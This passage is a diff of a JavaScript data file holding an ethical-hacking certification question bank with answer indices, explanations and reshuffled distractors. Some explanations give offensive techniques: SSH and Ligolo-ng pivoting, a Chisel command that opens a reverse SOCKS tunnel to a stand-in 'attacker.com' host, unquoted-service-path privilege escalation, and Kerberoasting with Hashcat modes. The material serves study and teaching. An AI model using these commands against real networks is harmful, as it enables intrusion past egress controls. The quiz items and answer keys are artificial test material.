+      "Gray-Box Testing (Partial Knowledge)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Black-box testing simulates an external adversary with no inside knowledge. White-box (Clear-box) provides full architectural documentation, source code, and network diagrams. Gray-box (Translucent-box) provides partial knowledge (e.g., standard user credentials) to simulate an insider threat.",
+     "id_options": [
       "Compliance-oriented approach",
       "Goal-oriented approach",
       "Black-Box Testing (Blind Testing)",
       "Compliance-Oriented Penetration Testing Approach"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Black-box testing simulates an external adversary with no inside knowledge. White-box (Clear-box) provides full architectural documentation, source code, and network diagrams. Gray-box (Translucent-box) provides partial knowledge (e.g., standard user credentials) to simulate an insider threat."
+     ]
     },
     {
      "number": 42,
@@ -29941,14 +32709,20 @@ window.DESCRIPTION_SOURCE = {
       "What comprehensive cybersecurity testing methodology developed by Pete Herzog measures operational security based on quantifiable metrics called 'RAVs' (Risk Assessment Values)?"
      ],
      "options": [
+      "Open Source Security Testing Methodology Manual (OSSTMM)",
+      "Information Systems Security Assessment Framework (ISSAF)",
+      "OWASP Web Security Testing Guide (WSTG)",
+      "Penetration Testing Execution Standard (PTES)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "OSSTMM (maintained by ISECOM) focuses on scientific, peer-reviewed methodology. It evaluates five operational security channels: Human, Physical, Wireless, Telecommunications, and Data Networks, measuring operational security through operational metrics.",
+     "id_options": [
       "Security audit",
       "Open Source Security Testing Methodology Manual (OSSTMM)",
       "Identifying weaknesses before malicious attackers exploit them",
       "Vulnerability scanning"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "OSSTMM (maintained by ISECOM) focuses on scientific, peer-reviewed methodology. It evaluates five operational security channels: Human, Physical, Wireless, Telecommunications, and Data Networks, measuring operational security through operational metrics."
+     ]
     },
     {
      "number": 43,
@@ -30852,14 +33626,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the correct chronological sequence of the five traditional ethical hacking phases according to EC-Council methodology?"
      ],
      "options": [
+      "1) Reconnaissance, 2) Scanning, 3) Gaining Access, 4) Maintaining Access, 5) Clearing Tracks",
+      "1) Reconnaissance, 2) Gaining Access, 3) Scanning, 4) Maintaining Access, 5) Clearing Tracks",
+      "1) Reconnaissance, 2) Scanning, 3) Maintaining Access, 4) Gaining Access, 5) Clearing Tracks",
+      "1) Scanning, 2) Reconnaissance, 3) Gaining Access, 4) Clearing Tracks, 5) Maintaining Access"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Reconnaissance gathers intelligence passively/actively; Scanning discovers open ports and vulnerabilities; Gaining Access exploits flaws to acquire a foothold; Maintaining Access establishes persistence; and Clearing Tracks removes log artifacts and backdoors to conclude the engagement.",
+     "id_options": [
       "Domain names, IP addresses, network information, and publicly available employee information",
       "1) Reconnaissance, 2) Scanning, 3) Gaining Access, 4) Maintaining Access, 5) Clearing Tracks",
       "To return the environment to its agreed operational state",
       "It provides information that helps identify potential attack paths and weaknesses"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Reconnaissance gathers intelligence passively/actively; Scanning discovers open ports and vulnerabilities; Gaining Access exploits flaws to acquire a foothold; Maintaining Access establishes persistence; and Clearing Tracks removes log artifacts and backdoors to conclude the engagement."
+     ]
     },
     {
      "number": 103,
@@ -30868,14 +33648,20 @@ window.DESCRIPTION_SOURCE = {
       "What Windows privilege escalation vulnerability occurs when a service binary path contains spaces and lacks enclosing quotation marks (e.g., C:\\Program Files\\My Service\\service.exe)?"
      ],
      "options": [
+      "Unquoted Service Path Vulnerability",
+      "DLL Search Order Hijacking Vulnerability",
+      "Weak Service Binary Permissions",
+      "AlwaysInstallElevated Misconfiguration"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "When Windows starts a service with an unquoted path containing spaces, the Service Control Manager interprets the spaces as delimiters and attempts to execute programs sequentially: 1) C:\\Program.exe, 2) C:\\Program Files\\My.exe, before finally reaching the true binary. An attacker with write access to C:\\ can plant a malicious Program.exe to execute with SYSTEM privileges upon reboot.",
+     "id_options": [
       "National Institute of Standards and Technology",
       "Open Source Security Testing Methodology Manual",
       "Unquoted Service Path Vulnerability",
       "Gray-box testing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "When Windows starts a service with an unquoted path containing spaces, the Service Control Manager interprets the spaces as delimiters and attempts to execute programs sequentially: 1) C:\\Program.exe, 2) C:\\Program Files\\My.exe, before finally reaching the true binary. An attacker with write access to C:\\ can plant a malicious Program.exe to execute with SYSTEM privileges upon reboot."
+     ]
     },
     {
      "number": 104,
@@ -30884,14 +33670,20 @@ window.DESCRIPTION_SOURCE = {
       "What OpenSSH command establishes a local SOCKS5 proxy on port 1080 that routes traffic dynamically through a compromised remote pivot host?"
      ],
      "options": [
+      "ssh -R 1080:localhost:22 user@pivot_host",
+      "ssh -L 1080:localhost:80 user@pivot_host",
+      "ssh -D 1080 -N -f user@pivot_host",
+      "ssh -X -p 1080 user@pivot_host"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The -D 1080 flag instructs the OpenSSH client to allocate a local SOCKS4/SOCKS5 proxy listening on port 1080. When combined with tools like proxychains, any application (e.g., proxychains nmap -sT 10.10.10.50) will have its traffic dynamically tunneled through the encrypted SSH session.",
+     "id_options": [
       "Open Web Application Security Project",
       "Gray-box testing",
       "ssh -D 1080 -N -f user@pivot_host",
       "Port scanning"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The -D 1080 flag instructs the OpenSSH client to allocate a local SOCKS4/SOCKS5 proxy listening on port 1080. When combined with tools like proxychains, any application (e.g., proxychains nmap -sT 10.10.10.50) will have its traffic dynamically tunneled through the encrypted SSH session."
+     ]
     },
     {
      "number": 105,
@@ -30900,14 +33692,20 @@ window.DESCRIPTION_SOURCE = {
       "What fast TCP/UDP tunneling tool written in Go encapsulates traffic over HTTP and WebSockets, making it ideal for pivoting across egress-restricted firewalls?"
      ],
      "options": [
+      "Nikto",
+      "Chisel",
+      "Netcat",
+      "Responder"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Chisel creates a secure, encrypted tunnel over HTTP using WebSockets. Because firewalls and application proxies rarely block outbound HTTP/HTTPS traffic, running a Chisel client (chisel client attacker.com:443 R:1080:socks) effortlessly punches a reverse SOCKS proxy through corporate egress filters.",
+     "id_options": [
       "Open Web Application Security Project",
       "National Institute of Standards and Technology",
       "Post-attack phase",
       "Chisel"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Chisel creates a secure, encrypted tunnel over HTTP using WebSockets. Because firewalls and application proxies rarely block outbound HTTP/HTTPS traffic, running a Chisel client (chisel client attacker.com:443 R:1080:socks) effortlessly punches a reverse SOCKS proxy through corporate egress filters."
+     ]
     },
     {
      "number": 106,
@@ -30916,14 +33714,20 @@ window.DESCRIPTION_SOURCE = {
       "What advanced pivoting tool utilizes a virtual TUN interface on the attacker's machine to establish a true Layer-3 network route into target subnets without needing proxychains?"
      ],
      "options": [
+      "SOCKS4a with Netcat",
+      "Ligolo-ng",
+      "Chisel",
+      "Metasploit autoroute only"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Unlike userland SOCKS proxies (which cannot route raw ICMP or SYN packets), Ligolo-ng establishes a virtual TUN adapter on the penetration tester's Linux kernel. Once connected to the compromised agent, the tester adds a kernel route (ip route add 10.10.10.0/24 dev ligolo), enabling native Nmap SYN scans and tools to execute directly.",
+     "id_options": [
       "Open Web Application Security Project",
       "Reporting or post-attack phase",
       "Ligolo-ng",
       "Information Systems Security Assessment Framework"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Unlike userland SOCKS proxies (which cannot route raw ICMP or SYN packets), Ligolo-ng establishes a virtual TUN adapter on the penetration tester's Linux kernel. Once connected to the compromised agent, the tester adds a kernel route (ip route add 10.10.10.0/24 dev ligolo), enabling native Nmap SYN scans and tools to execute directly."
+     ]
     },
     {
      "number": 107,
@@ -31727,14 +34531,20 @@ window.DESCRIPTION_SOURCE = {
       "What primary United States federal statute criminalizes unauthorized access to computers and protected computer systems?"
      ],
      "options": [
+      "Digital Millennium Copyright Act (DMCA / 17 U.S.C. § 1201)",
+      "Federal Information Security Management Act (FISMA / 44 U.S.C. § 3541)",
+      "Computer Fraud and Abuse Act (CFAA / 18 U.S.C. § 1030)",
+      "Electronic Communications Privacy Act (ECPA / 18 U.S.C. § 2510)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The CFAA makes it a federal crime to knowingly access a protected computer without authorization or exceed authorized access. Ethical hackers must maintain strict adherence to written scoping agreements to ensure their testing actions do not expose them to criminal liability.",
+     "id_options": [
       "To reduce the immediate impact of testing activities on production systems",
       "To identify potential vulnerabilities or security weaknesses introduced by the changes",
       "Schedule tests during agreed maintenance or testing windows",
       "Computer Fraud and Abuse Act (CFAA / 18 U.S.C. § 1030)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The CFAA makes it a federal crime to knowingly access a protected computer without authorization or exceed authorized access. Ethical hackers must maintain strict adherence to written scoping agreements to ensure their testing actions do not expose them to criminal liability."
+     ]
     },
     {
      "number": 161,
@@ -32268,14 +35078,20 @@ window.DESCRIPTION_SOURCE = {
       "What NIST publication serves as the authoritative Technical Guide to Information Security Testing and Assessment?"
      ],
      "options": [
+      "NIST SP 800-115",
+      "NIST SP 800-53",
+      "NIST SP 800-37",
+      "NIST SP 800-61"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "NIST SP 800-115 outlines four formal phases: 1) Planning (scoping and RoE), 2) Discovery (information gathering and vulnerability analysis), 3) Attack (verification and privilege escalation), and 4) Reporting (remediation and findings presentation).",
+     "id_options": [
       "Reporting testing incidents and unexpected impacts promptly",
       "NIST SP 800-115",
       "PTES",
       "Executive summary"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "NIST SP 800-115 outlines four formal phases: 1) Planning (scoping and RoE), 2) Discovery (information gathering and vulnerability analysis), 3) Attack (verification and privilege escalation), and 4) Reporting (remediation and findings presentation)."
+     ]
     },
     {
      "number": 197,
@@ -32284,14 +35100,20 @@ window.DESCRIPTION_SOURCE = {
       "What section of a professional penetration testing report is written specifically for executive leadership and board members, summarizing business impact and overall risk posture without technical jargon?"
      ],
      "options": [
+      "Technical Findings Section",
+      "Appendix of Tool Output",
+      "Executive Summary",
+      "Remediation Test Plan"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Executive Summary provides high-level business leaders with a strategic overview of the assessment. It includes risk scorecards, business impact analyses, governance recommendations, and overall security posture summaries, reserving technical proof-of-concept steps and remediation commands for the technical findings section.",
+     "id_options": [
       "Strong analytical and problem-solving skills",
       "Confidentiality",
       "Executive Summary",
       "Networking, operating systems, and application security"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The Executive Summary provides high-level business leaders with a strategic overview of the assessment. It includes risk scorecards, business impact analyses, governance recommendations, and overall security posture summaries, reserving technical proof-of-concept steps and remediation commands for the technical findings section."
+     ]
     }
    ]
   },
@@ -32307,14 +35129,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of attack occurs when an adversary tampers with server hardware or router firmware during manufacturing prior to delivery?"
      ],
      "options": [
+      "Passive Attack",
+      "Distribution / Supply Chain Attack",
+      "Insider Attack",
+      "Close-In Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Distribution (Supply Chain) attacks involve tampering with hardware or software components during manufacturing, transit, or distribution channels.",
+     "id_options": [
       "Steghide",
       "Distribution / Supply Chain Attack",
       "NSLookup",
       "Steganography"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Distribution (Supply Chain) attacks involve tampering with hardware or software components during manufacturing, transit, or distribution channels."
+     ]
     },
     {
      "number": 2,
@@ -32323,14 +35151,20 @@ window.DESCRIPTION_SOURCE = {
       "Which framework element models an intrusion by connecting four core nodes: Adversary, Infrastructure, Capability, and Victim?"
      ],
      "options": [
+      "Cyber Kill Chain Methodology",
+      "MITRE ATT&CK Framework",
+      "Diamond Model of Intrusion Analysis",
+      "STRIDE Threat Model"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Diamond Model of Intrusion Analysis maps every cyber event to four interconnected nodes: Adversary, Capability, Infrastructure, and Victim.",
+     "id_options": [
       "SPF (Sender Policy Framework)",
       "Diamond Model of Intrusion Analysis",
       "IPv6 address resolution record",
       "Digital Watermarking"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The Diamond Model of Intrusion Analysis maps every cyber event to four interconnected nodes: Adversary, Capability, Infrastructure, and Victim."
+     ]
     },
     {
      "number": 3,
@@ -32339,14 +35173,20 @@ window.DESCRIPTION_SOURCE = {
       "What DNS TXT protocol record specifies which IP addresses are authorized to transmit outbound email on behalf of an enterprise domain (v=spf1 ip4:192.168.1.10 ~all)?"
      ],
      "options": [
+      "MX (Mail Exchanger)",
+      "DKIM (DomainKeys Identified Mail)",
+      "DMARC (Domain-based Message Authentication)",
+      "SPF (Sender Policy Framework)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "SPF (Sender Policy Framework) is a DNS TXT record that defines authorized sending IP addresses for a domain.",
+     "id_options": [
       "SPF (Sender Policy Framework)",
       "Static Network Address Translation",
       "Distribution / Supply Chain Attack",
       "IPSEC"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "SPF (Sender Policy Framework) is a DNS TXT record that defines authorized sending IP addresses for a domain."
+     ]
     },
     {
      "number": 4,
@@ -32355,14 +35195,20 @@ window.DESCRIPTION_SOURCE = {
       "What DNS authentication record instructs receiving mail servers to reject (p=reject) outbound emails that fail both SPF and DKIM checks?"
      ],
      "options": [
+      "SPF",
+      "MX",
+      "DKIM",
+      "DMARC"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "DMARC (Domain-based Message Authentication, Reporting, and Conformance) allows domain owners to declare how receiver mail servers should handle failed SPF/DKIM emails.",
+     "id_options": [
       "Scanning networks",
       "DMARC",
       "Logic tier",
       "No response"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "DMARC (Domain-based Message Authentication, Reporting, and Conformance) allows domain owners to declare how receiver mail servers should handle failed SPF/DKIM emails."
+     ]
     },
     {
      "number": 5,
@@ -32371,14 +35217,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source steganography command-line utility allows users to embed secret files inside JPEG, BMP, WAV, or AU carrier files using a passphrase, as well as extract embedded payloads?"
      ],
      "options": [
+      "VeraCrypt",
+      "Snow",
+      "Steghide",
+      "OpenPuff Viewer"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Steghide is a popular open-source steganography tool used to embed or extract hidden data within image and audio files.",
+     "id_options": [
       "Logic tier",
       "Steghide",
       "Steganography",
       "VRFY"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Steghide is a popular open-source steganography tool used to embed or extract hidden data within image and audio files."
+     ]
     },
     {
      "number": 6,
@@ -32387,14 +35239,20 @@ window.DESCRIPTION_SOURCE = {
       "What term describes hiding secret messages or files inside another non-secret medium (such as an image or audio file) so that the very existence of the secret message is concealed?"
      ],
      "options": [
+      "Digital Watermarking",
+      "Steganography",
+      "Obfuscation",
+      "Cryptography"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Steganography is the practice of concealing a file, message, image, or video within another medium.",
+     "id_options": [
       "IPv6 address resolution record",
       "Steghide",
       "Distribution / Supply Chain Attack",
       "Steganography"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Steganography is the practice of concealing a file, message, image, or video within another medium."
+     ]
     },
     {
      "number": 7,
@@ -32403,14 +35261,20 @@ window.DESCRIPTION_SOURCE = {
       "What mathematical problem provides the foundational security assumption for the RSA public-key cryptosystem?"
      ],
      "options": [
+      "Elliptic Curve Discrete Logarithm Problem (Point multiplication on a curve)",
+      "Prime Factorization Problem (Difficulty of factoring large prime products n = p × q)",
+      "Discrete Logarithm Problem (Difficulty of computing exponents in a finite field)",
+      "Subset Sum Problem (Difficulty of finding a set that adds to a given total)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "RSA security relies on the difficulty of factoring the product of two large prime numbers (n = p · q).",
+     "id_options": [
       "Cryptographic Model Signature & Hash Verification (SHA-256 / GPG signing)",
       "1) Categorize, 2) Select, 3) Implement, 4) Assess, 5) Authorize, 6) Monitor.",
       "The Domain Controller (running the Authentication Service and Ticket Granting Service on TCP/UDP port 88)",
       "Prime Factorization Problem (Difficulty of factoring large prime products n = p × q)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "RSA security relies on the difficulty of factoring the product of two large prime numbers (n = p · q)."
+     ]
     },
     {
      "number": 8,
@@ -32419,14 +35283,20 @@ window.DESCRIPTION_SOURCE = {
       "What asymmetric key distribution algorithm allows two remote parties with no prior shared secrets to establish a shared secret key over an insecure public channel?"
      ],
      "options": [
+      "AES Key Wrap",
+      "HMAC Key Derivation",
+      "Diffie-Hellman (DH) Key Exchange",
+      "RSA Digital Signature Algorithm"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Diffie-Hellman key exchange enables two parties to negotiate a shared secret over an unencrypted channel.",
+     "id_options": [
       "IPSEC",
       "Distribution / Supply Chain Attack",
       "Diffie-Hellman (DH) Key Exchange",
       "SPF (Sender Policy Framework)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Diffie-Hellman key exchange enables two parties to negotiate a shared secret over an unencrypted channel."
+     ]
     },
     {
      "number": 9,
@@ -32435,14 +35305,20 @@ window.DESCRIPTION_SOURCE = {
       "What technique embeds watermark metadata into digital media files (images, audio, video) to prove intellectual property ownership and track illegal distribution without interfering with normal playback?"
      ],
      "options": [
-      "IPv6 address resolution record",
-      "Scanning networks",
-      "No response",
+      "Steganography",
+      "File Hashing",
+      "Digital Signature",
       "Digital Watermarking"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Digital Watermarking embeds identification signals directly into digital media for copyright protection."
+     "note": "Digital Watermarking embeds identification signals directly into digital media for copyright protection.",
+     "id_options": [
+      "IPv6 address resolution record",
+      "Scanning networks",
+      "No response",
+      "Digital Watermarking"
+     ]
     },
     {
      "number": 10,
@@ -32452,13 +35328,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "VRFY",
-      "Digital Watermarking",
-      "Steganography",
-      "Diamond Model of Intrusion Analysis"
+      "EXPN",
+      "CHK",
+      "RCPT"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "The VRFY commands enables SMTP clients to send an invitation to an SMTP server to verify that mail for a selected user name resides on the server. The VRFY command is defined in RFC 821.The server sends a response indicating whether the user is local or not, whether mail are going to be forwarded, and so on."
+     "note": "The VRFY commands enables SMTP clients to send an invitation to an SMTP server to verify that mail for a selected user name resides on the server. The VRFY command is defined in RFC 821.The server sends a response indicating whether the user is local or not, whether mail are going to be forwarded, and so on.",
+     "id_options": [
+      "VRFY",
+      "Digital Watermarking",
+      "Steganography",
+      "Diamond Model of Intrusion Analysis"
+     ]
     },
     {
      "number": 11,
@@ -32467,14 +35349,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following allows attackers to draw a map or outline the target organization's network infrastructure to know about the actual environment that they are going to hack?"
      ],
      "options": [
+      "Maintaining access",
+      "Covering tracks",
+      "Vulnerability assessment",
+      "Scanning networks"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Scanning networks allows attackers to draw a map or outline the target organization's network infrastructure to know about the actual environment that they are going to hack. Scanning can help the attacker identify the IP addresses, operating systems, open ports, and running services of the systems connected to the target network. This information can then be used to identify vulnerabilities and plan further attacks.",
+     "id_options": [
       "Static Network Address Translation",
       "Steganography",
       "Scanning networks",
       "No response"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Scanning networks allows attackers to draw a map or outline the target organization's network infrastructure to know about the actual environment that they are going to hack. Scanning can help the attacker identify the IP addresses, operating systems, open ports, and running services of the systems connected to the target network. This information can then be used to identify vulnerabilities and plan further attacks."
+     ]
     },
     {
      "number": 12,
@@ -32483,14 +35371,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following tools can be used to perform a zone transfer?"
      ],
      "options": [
+      "Netstat",
+      "ARP",
+      "Tracert",
+      "NSLookup"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "Steganography",
       "NSLookup",
       "Steghide",
       "Logic tier"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 13,
@@ -32499,14 +35393,20 @@ window.DESCRIPTION_SOURCE = {
       "Which address translation scheme would allow a single public IP address to always correspond to a single machine on an internal network, allowing \"server publishing\"?"
      ],
      "options": [
-      "Scanning networks",
-      "DMARC",
-      "Digital Watermarking",
+      "Overloading Port Address Translation",
+      "Dynamic Network Address Translation",
+      "Dynamic Port Address Translation",
       "Static Network Address Translation"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Static Network Address Translation (Static NAT) is the address translation scheme that allows a single public IP address to always correspond to a single machine on an internal network. This setup is often used for \"server publishing\", where internal servers (like a web server or email server) are made accessible to external clients via a fixed public IP address."
+     "note": "Static Network Address Translation (Static NAT) is the address translation scheme that allows a single public IP address to always correspond to a single machine on an internal network. This setup is often used for \"server publishing\", where internal servers (like a web server or email server) are made accessible to external clients via a fixed public IP address.",
+     "id_options": [
+      "Scanning networks",
+      "DMARC",
+      "Digital Watermarking",
+      "Static Network Address Translation"
+     ]
     },
     {
      "number": 14,
@@ -32515,14 +35415,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the proper response for a NULL scan if the port is open?"
      ],
      "options": [
+      "RST",
+      "FIN",
+      "No response",
+      "SYN-ACK"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A NULL scan is a type of port scanning technique where the attacker sends a packet with no flags set (i.e., no SYN, ACK, FIN, or any other flag). According to the TCP protocol, different responses from the target system indicate the state of the port: 1) If the port is open, the correct behavior is that the target system will not respond at all.",
+     "id_options": [
       "No response",
       "Distribution / Supply Chain Attack",
       "IPv6 address resolution record",
       "Static Network Address Translation"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A NULL scan is a type of port scanning technique where the attacker sends a packet with no flags set (i.e., no SYN, ACK, FIN, or any other flag). According to the TCP protocol, different responses from the target system indicate the state of the port: 1) If the port is open, the correct behavior is that the target system will not respond at all."
+     ]
     },
     {
      "number": 15,
@@ -32532,13 +35438,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "IPSEC",
-      "IPv6 address resolution record",
-      "DMARC",
-      "Diffie-Hellman (DH) Key Exchange"
+      "PPP",
+      "SET",
+      "PEM"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "No explanation available"
+     "note": "No explanation available",
+     "id_options": [
+      "IPSEC",
+      "IPv6 address resolution record",
+      "DMARC",
+      "Diffie-Hellman (DH) Key Exchange"
+     ]
     },
     {
      "number": 16,
@@ -32547,14 +35459,20 @@ window.DESCRIPTION_SOURCE = {
       "Which tier in the N-tier application architecture is responsible for moving and processing data between the tiers?"
      ],
      "options": [
+      "Application tier",
+      "Logic tier",
+      "Data tier",
+      "Presentation tier"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "SPF (Sender Policy Framework)",
       "Distribution / Supply Chain Attack",
       "Scanning networks",
       "Logic tier"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 17,
@@ -32563,14 +35481,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the purpose of DNS AAAA record?"
      ],
      "options": [
+      "Address prefix record",
+      "Address database record",
+      "IPv6 address resolution record",
+      "Authorization, Authentication and Auditing record"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "IPv6 address resolution record",
       "Logic tier",
       "VRFY",
       "Scanning networks"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 18,
@@ -32579,14 +35503,20 @@ window.DESCRIPTION_SOURCE = {
       "Identify the UDP port that Network Time Protocol (NTP) uses as its primary means of communication?"
      ],
      "options": [
+      "69",
+      "113",
+      "123",
+      "161"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Network Time Protocol (NTP) uses UDP port 123 as its primary means of communication. NTP is used to synchronize the clocks of computers over a network and relies on this port to send and receive time synchronization requests and responses.",
+     "id_options": [
       "110",
       "161",
       "53",
       "123"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The Network Time Protocol (NTP) uses UDP port 123 as its primary means of communication. NTP is used to synchronize the clocks of computers over a network and relies on this port to send and receive time synchronization requests and responses."
+     ]
     },
     {
      "number": 19,
@@ -32595,14 +35525,20 @@ window.DESCRIPTION_SOURCE = {
       "Which GUI tool included with Windows Server allows administrators and auditors to connect, search, and browse LDAP directory trees in Active Directory?"
      ],
      "options": [
+      "eventvwr.exe",
+      "nbtstat.exe",
+      "ldp.exe",
+      "regedit.exe"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "ldp.exe is the native Windows graphical LDAP client used to perform search, bind, and modification operations against Active Directory.",
+     "id_options": [
       "Role-Based Access Control (RBAC)",
       "Privileged Access Management (PAM)",
       "ldp.exe",
       "Attribute-Based Access Control (ABAC)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "ldp.exe is the native Windows graphical LDAP client used to perform search, bind, and modification operations against Active Directory."
+     ]
     },
     {
      "number": 20,
@@ -32611,14 +35547,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Active Directory tool uses graph theory to visually map privilege escalation paths, domain admin relationships, and misconfigured ACLs?"
      ],
      "options": [
+      "BloodHound",
+      "Mimikatz",
+      "PowerSploit",
+      "Responder"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "BloodHound uses graph theory to reveal hidden relationships and attack paths within an Active Directory environment.",
+     "id_options": [
       "Role-Based Access Control (RBAC)",
       "Ticket Granting Ticket (TGT)",
       "BloodHound",
       "Attribute-Based Access Control (ABAC)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "BloodHound uses graph theory to reveal hidden relationships and attack paths within an Active Directory environment."
+     ]
     },
     {
      "number": 21,
@@ -32627,14 +35569,20 @@ window.DESCRIPTION_SOURCE = {
       "What standard port is used for secure encrypted LDAP (LDAPS)?"
      ],
      "options": [
+      "TCP 3268",
+      "TCP 993",
+      "TCP 389",
+      "TCP 636"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "LDAPS (LDAP over SSL/TLS) operates over TCP port 636. Unencrypted LDAP operates over TCP port 389.",
+     "id_options": [
       "TCP 636",
       "TCP 3389",
       "TCP 21",
       "TCP 445"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "LDAPS (LDAP over SSL/TLS) operates over TCP port 636. Unencrypted LDAP operates over TCP port 389."
+     ]
     },
     {
      "number": 22,
@@ -32643,14 +35591,20 @@ window.DESCRIPTION_SOURCE = {
       "What Active Directory attack involves requesting Kerberos Ticket Granting Service (TGS) tickets for service accounts with Service Principal Names (SPNs) to crack their passwords offline?"
      ],
      "options": [
+      "Kerberoasting",
+      "Pass-the-Hash",
+      "Golden Ticket",
+      "AS-REP Roasting"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Any authenticated domain user can request a TGS ticket for any registered SPN. The Kerberos Key Distribution Center (KDC) encrypts the ticket using the NTLM hash of the service account. The attacker extracts the ticket from memory or network traffic and executes offline brute-force cracking using Hashcat mode 13100.",
+     "id_options": [
       "DCSync Attack (Mimikatz lsadump::dcsync)",
       "OpenID Connect (OIDC)",
       "Mandatory Access Control (MAC)",
       "Kerberoasting"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Any authenticated domain user can request a TGS ticket for any registered SPN. The Kerberos Key Distribution Center (KDC) encrypts the ticket using the NTLM hash of the service account. The attacker extracts the ticket from memory or network traffic and executes offline brute-force cracking using Hashcat mode 13100."
+     ]
     },
     {
      "number": 23,
@@ -32659,14 +35613,20 @@ window.DESCRIPTION_SOURCE = {
       "What Active Directory attack targets user accounts configured with the 'Do not require Kerberos preauthentication' attribute (UF_DONT_REQUIRE_PREAUTH)?"
      ],
      "options": [
-      "FIDO2 / WebAuthn (W3C Web Authentication)",
-      "ldp.exe",
-      "Role-Based Access Control (RBAC)",
+      "DCShadow",
+      "Kerberoasting",
+      "Silver Ticket",
       "AS-REP Roasting"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Normally, Kerberos requires pre-authentication: the user must encrypt a timestamp with their password hash before receiving an AS-REP. If pre-authentication is disabled, an attacker requests an AS-REP for that user without knowing the password; the KDC responds with an encrypted ticket that can be cracked offline using Hashcat mode 18200."
+     "note": "Normally, Kerberos requires pre-authentication: the user must encrypt a timestamp with their password hash before receiving an AS-REP. If pre-authentication is disabled, an attacker requests an AS-REP for that user without knowing the password; the KDC responds with an encrypted ticket that can be cracked offline using Hashcat mode 18200.",
+     "id_options": [
+      "FIDO2 / WebAuthn (W3C Web Authentication)",
+      "ldp.exe",
+      "Role-Based Access Control (RBAC)",
+      "AS-REP Roasting"
+     ]
     },
     {
      "number": 24,
@@ -32675,14 +35635,20 @@ window.DESCRIPTION_SOURCE = {
       "What Active Directory attack abuses replication rights (DS-Replication-Get-Changes-All) to impersonate a Domain Controller and extract password hashes for all domain accounts via the Directory Replication Service (DRS) protocol?"
      ],
      "options": [
-      "Privileged Access Management (PAM)",
-      "Discretionary Access Control (DAC)",
